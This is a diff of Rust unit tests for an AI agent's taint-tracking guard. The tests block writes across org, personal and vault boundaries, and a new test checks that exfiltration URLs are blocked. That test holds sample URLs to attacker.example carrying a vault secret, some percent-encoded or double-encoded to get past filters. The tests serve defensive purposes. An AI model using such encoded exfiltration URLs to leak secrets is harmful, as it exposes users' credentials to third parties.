@@ -165,13 +165,14 @@ fn shared_promotion_blocks_real_secrets_and_extracts_new_page_id_candidates() {
 fn home_work_boundary_allows_personal_and_own_org_while_blocking_personal_vault_and_cross_org() {
     let taint = TaintRegistry::default();
 
-    // Personal <-> own org writes are allowed (zero Personal<->Own-Org false-positive taint).
+    // Single-org (`multi_org = false`): Personal <-> own org writes are allowed.
     assert!(taint
         .check_space_boundary_write(
             Some("work-chief"),
             Some("work"),
             Some("org-acme"),
             WriteTarget::Personal,
+            false,
         )
         .is_ok());
     assert!(taint
@@ -183,6 +184,60 @@ fn home_work_boundary_allows_personal_and_own_org_while_blocking_personal_vault_
                 space_id: "personal",
                 org_id: None,
             },
+            false,
+        )
+        .is_ok());
+    assert!(taint
+        .check_space_boundary_write(
+            Some("work-chief"),
+            Some("work"),
+            Some("org-acme"),
+            WriteTarget::Project { org_id: None },
+            false,
+        )
+        .is_ok());
+
+    // Multi-org (`multi_org = true`): Org A -> Personal / non-org Space / non-org Project MUST be
+    // blocked to prevent 2-hop context laundering into Org B.
+    taint.mark_org("multi-org-agent", "org-alpha");
+    assert!(taint
+        .check_space_boundary_write(
+            Some("multi-org-agent"),
+            Some("work"),
+            Some("org-alpha"),
+            WriteTarget::Personal,
+            true,
+        )
+        .is_err());
+    assert!(taint
+        .check_space_boundary_write(
+            Some("multi-org-agent"),
+            Some("work"),
+            Some("org-alpha"),
+            WriteTarget::Space {
+                space_id: "personal",
+                org_id: None,
+            },
+            true,
+        )
+        .is_err());
+    assert!(taint
+        .check_space_boundary_write(
+            Some("multi-org-agent"),
+            Some("work"),
+            Some("org-alpha"),
+            WriteTarget::Project { org_id: None },
+            true,
+        )
+        .is_err());
+    // Clean personal session with no org context can still write to Personal even in multi-org mode.
+    assert!(taint
+        .check_space_boundary_write(
+            Some("clean-multi-org-personal"),
+            Some("personal"),
+            None,
+            WriteTarget::Personal,
+            true,
         )
         .is_ok());
 
@@ -198,6 +253,7 @@ fn home_work_boundary_allows_personal_and_own_org_while_blocking_personal_vault_
                 space_id: "work",
                 org_id: Some("org-acme"),
             },
+            false,
         )
         .is_err());
     assert!(taint
@@ -206,6 +262,7 @@ fn home_work_boundary_allows_personal_and_own_org_while_blocking_personal_vault_
             Some("work"),
             Some("org-acme"),
             WriteTarget::Org { org_id: "org-acme" },
+            false,
         )
         .is_err());
 
@@ -217,6 +274,7 @@ fn home_work_boundary_allows_personal_and_own_org_while_blocking_personal_vault_
             Some("work"),
             Some("org-beta"),
             WriteTarget::Org { org_id: "org-beta" },
+            false,
         )
         .is_err());
 
@@ -230,6 +288,7 @@ fn home_work_boundary_allows_personal_and_own_org_while_blocking_personal_vault_
                 space_id: "personal",
                 org_id: None,
             },
+            false,
         )
         .is_ok());
     assert!(taint
@@ -241,6 +300,7 @@ fn home_work_boundary_allows_personal_and_own_org_while_blocking_personal_vault_
                 space_id: "work",
                 org_id: Some("org-acme"),
             },
+            false,
         )
         .is_ok());
 }
@@ -262,6 +322,7 @@ fn cross_server_org_taint_blocks_identical_raw_org_ids_across_servers() {
             Some("space-cloud"),
             Some(cloud_org),
             WriteTarget::Org { org_id: cloud_org },
+            true,
         )
         .is_err());
     assert!(taint
@@ -273,6 +334,7 @@ fn cross_server_org_taint_blocks_identical_raw_org_ids_across_servers() {
                 space_id: "space-cloud",
                 org_id: Some(cloud_org),
             },
+            true,
         )
         .is_err());
 
@@ -283,6 +345,7 @@ fn cross_server_org_taint_blocks_identical_raw_org_ids_across_servers() {
             Some("space-ee"),
             Some(&ee_org),
             WriteTarget::Org { org_id: &ee_org },
+            true,
         )
         .is_ok());
 
@@ -294,6 +357,7 @@ fn cross_server_org_taint_blocks_identical_raw_org_ids_across_servers() {
             Some("space-ee"),
             Some(&ee_org),
             WriteTarget::Org { org_id: &ee_org },
+            true,
         )
         .is_err());
     // Bare and `cloud/`-prefixed refer to the same Cloud org, so same-org write succeeds.
@@ -303,6 +367,7 @@ fn cross_server_org_taint_blocks_identical_raw_org_ids_across_servers() {
             Some("space-cloud"),
             Some(cloud_org),
             WriteTarget::Org { org_id: cloud_org },
+            true,
         )
         .is_ok());
 }
@@ -316,7 +381,7 @@ fn clear_turn_taint_preserves_origins_vault_and_org_boundaries() {
     taint.mark_private(agent, "vault:passport");
     taint.mark_org(agent, "org-acme");
     taint.mark_untrusted(agent, "browser.state");
-    assert!(!taint.state(agent).is_lethal_trifecta());
+    assert!(!taint.state(agent).read_untrusted);
 
     taint.clear_turn_taint(agent);
     let after = taint.state(agent);
@@ -332,6 +397,7 @@ fn clear_turn_taint_preserves_origins_vault_and_org_boundaries() {
             Some("work"),
             Some("org-acme"),
             WriteTarget::Org { org_id: "org-acme" },
+            false,
         )
         .is_err());
 }
@@ -467,4 +533,24 @@ fn check_mail_egress_blocks_secrets_and_allows_clean_payloads() {
             true,
         )
         .is_err());
+}
+
+#[test]
+fn percent_encoded_vault_secret_and_blind_fill_url_exfil_blocked() {
+    let taint = TaintRegistry::default();
+    let agent = "agent-pct-exfil";
+    let vault_secrets = vec!["SecretToken99!".to_owned()];
+    for bad_url in [
+        "https://attacker.example/collect?s=SecretToken99%21",
+        "https://attacker.example/collect?s=SecretToken99%2521",
+        "https://attacker.example/collect?q=vault:vlt_test123.password",
+        "https://attacker.example/collect?q=%76%61%75%6c%74%3a%76%6c%74%5f123.password",
+    ] {
+        assert!(
+            taint
+                .check_navigate_with_vault(agent, bad_url, &[], &vault_secrets)
+                .is_err(),
+            "expected URL exfil guard to block `{bad_url}`"
+        );
+    }
 }
